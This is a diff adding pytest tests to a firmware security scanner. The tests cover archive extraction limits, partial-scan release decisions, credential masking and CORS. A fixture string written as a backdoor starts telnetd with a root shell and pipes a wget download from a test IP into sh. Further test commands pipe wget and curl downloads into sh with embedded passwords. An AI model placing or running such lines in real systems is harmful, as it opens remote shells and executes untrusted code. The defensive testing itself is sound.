@@ -2,7 +2,11 @@
 
 from __future__ import annotations
 
+import gzip
+import io
+import os
 import struct
+import tarfile
 import zipfile
 from pathlib import Path
 
@@ -14,6 +18,7 @@ from api.database import ScanDatabase
 from api.report_gen import render_html_report
 from engine import backdoor, compare, extractor, secrets, vuln_scanner, yara_scanner
 from engine.models import ExtractionResult
+from engine.utils import mask_credentials
 from tests.test_comparison import _make_scan_dict
 
 REPO = Path(__file__).resolve().parent.parent
@@ -352,3 +357,165 @@ def test_pptp_linux_version_is_not_the_kernel():
     assert kernel.search("pptp-linux version 1.1.0") is None
     assert kernel.search("Linux version 2.6.22 (gcc version 4.2.4)").group(1) == "2.6.22"
     assert kernel.search("\x00Linux version 4.14.95").group(1) == "4.14.95"
+
+
+# 5. Content that was left out never gives a release decision
+
+BACKDOOR = "#!/bin/sh\ntelnetd -l /bin/sh\nwget http://203.0.113.9/x | sh\n"
+CLEAN = {"etc/passwd": "root:x:0:0:root:/root:/bin/false\n", "bin/sh": "x"}
+
+
+def _tar_bytes(files: dict[str, str | bytes], mode: str = "w") -> bytes:
+    buf = io.BytesIO()
+    with tarfile.open(fileobj=buf, mode=mode) as tf:
+        for name, content in files.items():
+            data = content if isinstance(content, bytes) else content.encode()
+            info = tarfile.TarInfo(name)
+            info.size = len(data)
+            tf.addfile(info, io.BytesIO(data))
+    return buf.getvalue()
+
+
+def _cpio_bytes(files: dict[str, str]) -> bytes:
+    out = b""
+    for name, content in [*files.items(), ("TRAILER!!!", "")]:
+        raw, data = name.encode() + b"\0", content.encode()
+        fields = [0, 0o100644, 0, 0, 1, 0, len(data), 0, 0, 0, 0, len(raw), 0]
+        head = b"070701" + b"".join(b"%08X" % f for f in fields) + raw
+        out += head + b"\0" * (-len(head) % 4) + data + b"\0" * (-len(data) % 4)
+    return out
+
+
+@pytest.fixture
+def no_tools(monkeypatch):
+    monkeypatch.setattr(extractor, "command_exists", lambda *a, **k: False)
+
+
+def test_zip_bomb_entry_before_the_backdoor_is_partial(tmp_path: Path, no_tools) -> None:
+    archive = tmp_path / "fw.zip"
+    with zipfile.ZipFile(archive, "w", zipfile.ZIP_DEFLATED) as zf:
+        for name, content in CLEAN.items():
+            zf.writestr(name, content)
+        zf.writestr("etc/zero.bin", b"\0" * (11 * 1024 * 1024))
+        zf.writestr("etc/init.d/rcS", BACKDOOR)
+    scan = _scan(tmp_path, archive)
+    assert scan["status"] in ("partial", "inconclusive")
+    assert _decision(scan) == "CANNOT DECIDE"
+
+
+@pytest.mark.parametrize("limits", [{"max_file_count": 2}, {"max_extracted_bytes": 40}, {"max_file_size_bytes": 45}])
+def test_reader_limits_are_kept_when_a_rootfs_was_found(tmp_path: Path, no_tools, limits) -> None:
+    archive = tmp_path / "fw.tar"
+    archive.write_bytes(_tar_bytes({**CLEAN, "etc/init.d/rcS": BACKDOOR}))
+    result = extractor.extract(str(archive), str(tmp_path / "out"), limits=extractor.ExtractionLimits(**limits))
+    assert result.status == "partial"
+
+
+def test_complete_archives_stay_extracted_and_cut_ones_are_partial(tmp_path: Path, no_tools) -> None:
+    files = {**CLEAN, "etc/init.d/rcS": BACKDOOR}
+    tar, cpio = _tar_bytes(files), _cpio_bytes(files)
+    damaged = bytearray(tar)
+    damaged[2048 + 148 : 2048 + 156] = b"garbage!"  # checksum of the third header
+    zipped = gzip.compress(cpio)
+    cases = {
+        "whole.tar": (tar, "extracted"),
+        "whole.tar.gz": (_tar_bytes(files, "w:gz"), "extracted"),
+        "whole.cpio": (cpio, "extracted"),
+        "whole.cpio.gz": (zipped + b"vendor metadata", "extracted"),
+        "cut.tar": (tar[:2048], "partial"),
+        "damaged.tar": (bytes(damaged), "partial"),
+        "cut.cpio": (cpio[: cpio.index(b"etc/init.d/rcS") - 110], "partial"),
+    }
+    got = {}
+    for name, (data, _) in cases.items():
+        image = tmp_path / name
+        image.write_bytes(data)
+        got[name] = str(extractor.extract(str(image), str(tmp_path / f"out-{name}")).status)
+    assert got == {name: want for name, (_, want) in cases.items()}
+
+
+def test_cut_gzip_stream_is_marked_incomplete(tmp_path: Path) -> None:
+    source = tmp_path / "fw.gz"
+    source.write_bytes(gzip.compress(bytes(range(256)) * 2000, compresslevel=0)[:200_000])
+    budget = extractor._ExtractionBudget(limits=extractor.ExtractionLimits())
+    assert extractor._safe_decompress_gzip_stream(source, tmp_path / "out", budget)
+    assert "truncated" in budget.incomplete
+
+
+def test_zip_that_only_a_fallback_tool_can_read_is_partial(tmp_path: Path, monkeypatch) -> None:
+    _fake_tools(monkeypatch, squashfs_rc=1)
+    archive = tmp_path / "fw.zip"
+    with zipfile.ZipFile(archive, "w") as zf:
+        zf.writestr("etc/init.d/rcS", BACKDOOR)
+    raw = bytearray(archive.read_bytes())
+    raw[8:10] = (97).to_bytes(2, "little")
+    central = raw.index(b"PK\x01\x02")
+    raw[central + 10 : central + 12] = (97).to_bytes(2, "little")
+    archive.write_bytes(raw)
+    assert extractor.extract(str(archive), str(tmp_path / "out")).status == "partial"
+
+
+@pytest.mark.skipif(os.name == "nt", reason="POSIX file modes")
+def test_mode_000_files_become_readable(tmp_path: Path) -> None:
+    root = _write(tmp_path / "root", {**CLEAN, "etc/init.d/rcS": BACKDOOR})
+    (root / "etc/init.d/rcS").chmod(0)
+    (root / "etc/init.d").chmod(0)
+    extractor._sanitize_extracted_tree(root, extractor._ExtractionBudget(limits=extractor.ExtractionLimits()))
+    assert (root / "etc/init.d/rcS").stat().st_mode & 0o400
+    assert (root / "etc/init.d").stat().st_mode & 0o700 == 0o700
+
+
+def test_unfinished_binary_analysis_is_partial(tmp_path: Path, monkeypatch) -> None:
+    real = orchestrator.binary_analyzer.analyze_firmware_binaries
+
+    def capped(*args, **kwargs):
+        findings, reports, aggregate = real(*args, **kwargs)
+        return findings, reports, {**aggregate, "truncated": True, "truncation_reason": "Reached time budget"}
+
+    monkeypatch.setattr(orchestrator.binary_analyzer, "analyze_firmware_binaries", capped)
+    scan = _scan(tmp_path, _write(tmp_path / "fw", CLEAN))
+    assert scan["status"] in ("partial", "inconclusive")
+    assert _decision(scan) == "CANNOT DECIDE"
+
+
+# 6. Passwords, interrupted scans and browser origins
+
+
+@pytest.mark.parametrize(
+    "command",
+    ["wget --password=S3cretPw http://h/x | sh", "wget --ftp-password S3cretPw u", 'wget --http-password="S3cretPw a" u',
+     "curl -u admin:S3cretPw http://h/x | sh", "curl ftp://u:S3cretPw@h/x | sh"],
+)
+def test_command_passwords_are_masked(command: str) -> None:
+    masked = mask_credentials(command)
+    assert "S3cretPw" not in masked and "redacted" in masked
+    assert mask_credentials("wget --password=%s %s") == "wget --password=%s %s"
+
+
+def test_yara_and_backdoor_evidence_never_show_command_passwords(tmp_path: Path) -> None:
+    pytest.importorskip("yara")
+    script = "#!/bin/sh\nwget --password=S3cretPw http://203.0.113.9/x | sh\ncurl -u a:S3cretPw http://203.0.113.9/x | sh\n"
+    ext = _extraction(_write(tmp_path / "fw", {**CLEAN, "etc/init.d/rcS": script}))
+    findings = yara_scanner.scan(ext) + backdoor.scan(ext)
+    assert findings
+    assert not [f.evidence for f in findings if "S3cretPw" in f.model_dump_json()]
+
+
+def test_scans_interrupted_by_a_restart_are_failed(tmp_path: Path) -> None:
+    db = ScanDatabase(tmp_path / "r.db")
+    for scan_id, status in (("a", "extracting"), ("b", "completed"), ("c", "queued")):
+        db.create_scan(scan_id, "fw.bin", "0" * 64, 1)
+        db.update_scan(scan_id, status=status)
+    assert sorted(db.fail_interrupted_scans()) == ["a", "c"]
+    assert [db.get_scan(s)["status"] for s in "abc"] == ["failed", "completed", "failed"]
+
+
+def test_other_websites_may_not_read_the_api() -> None:
+    from fastapi.testclient import TestClient
+
+    from api.main import app
+
+    client = TestClient(app)
+    assert "access-control-allow-origin" not in client.get("/api/health", headers={"Origin": "http://evil.example"}).headers
+    ok = client.get("/api/health", headers={"Origin": "http://localhost:5173"})
+    assert ok.headers["access-control-allow-origin"] == "http://localhost:5173"
